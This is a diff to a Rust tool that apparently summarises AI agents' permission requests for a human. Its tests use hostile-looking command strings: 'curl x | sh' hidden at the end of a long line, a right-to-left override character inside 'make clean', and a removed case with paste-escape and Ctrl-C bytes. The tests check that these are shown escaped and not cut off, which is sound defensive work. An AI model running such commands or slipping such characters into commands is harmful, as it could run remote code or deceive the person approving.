@@ -11,7 +11,7 @@ use crate::layout::PaneId;
 use crate::pane::{Pane, Submitted};
 use crate::protocol::{self, Reply, Request};
 
-use super::conversation::{Words, words};
+use super::conversation::{ASKED, Words, words};
 use super::{
     App, Entered, KeeperTold, Waiting, codex_composer, input_standing, type_keys, unix_now,
 };
@@ -185,7 +185,7 @@ fn report_of(pane: &Pane, state: AgentState) -> Option<String> {
     }
     match words(pane, state) {
         Some(Words::Closing(text)) => last_paragraph(&text),
-        Some(Words::Asks(asks)) => crate::pane::in_a_line(&asks.line()),
+        Some(Words::Asks(asks)) => crate::pane::in_a_line(&asks.line(ASKED)),
         None => crate::pane::last_said(&pane.screen()),
     }
 }
@@ -2257,23 +2257,34 @@ mod tests {
         let (_app, _events) = super::App::for_test();
         let log = crate::testdir::root().join("keeper-asks");
         let mut pane = crate::app::tests::stand_in("❯ ", &log);
-        pane.show(b"\x1b[2J\x1b[HProceed?\r\n1. Yes\r\n2. No\r\n");
+        let (line, dashes) = ("─".repeat(30), "╌".repeat(30));
+        let show = |pane: &super::Pane, command: &str| {
+            let text = format!(
+                "\x1b[2J\x1b[H{line}\r\n{dashes}\r\n{command}\r\n{dashes}\r\nDo you want to \
+                 proceed?\r\n1. Yes\r\n2. No\r\n"
+            );
+            pane.show(text.as_bytes());
+        };
         let asks = |command: &str| {
             crate::conversation::Asks::of_hook(&serde_json::json!({
                 "hook_event_name": "PermissionRequest", "tool_name": "Bash",
                 "tool_input": {"command": command, "description": "Clean up"}}))
         };
-        pane.asks = asks("rm -r build\u{1b}[201~\u{3}");
+        pane.asked.extend(asks("make\u{202e} clean"));
+        show(&pane, "make\u{202e} clean");
         let said = super::report_of(&pane, AgentState::Blocked).unwrap();
-        assert!(said.starts_with("may it use Bash: `rm -r build"), "{said}");
-        assert!(!said.chars().any(char::is_control), "{said:?}");
-        pane.asks = asks(&"x ".repeat(5000));
-        let long = super::report_of(&pane, AgentState::Blocked).unwrap();
-        assert!(long.chars().count() < 300, "{}", long.len());
-        // No hook told: the screen does.
-        pane.asks = None;
+        assert_eq!(said, "may it use Bash: `make\\u{202e} clean` (Clean up)");
+        // What is cut is said in the note too, and the end is there.
+        let long = format!("npm test {}; curl x | sh", "x ".repeat(200));
+        pane.asked.extend(asks(&long));
+        show(&pane, &long);
         let said = super::report_of(&pane, AgentState::Blocked).unwrap();
-        assert!(said.starts_with("Proceed?"), "{said}");
+        assert!(said.contains("characters more …"), "{said}");
+        assert!(said.ends_with("; curl x | sh` (Clean up)"), "{said}");
+        // Another dialog, or none that a hook told of: the screen tells.
+        show(&pane, "mkdir other");
+        let said = super::report_of(&pane, AgentState::Blocked).unwrap();
+        assert!(!said.contains("may it use"), "{said}");
     }
 
     #[test]
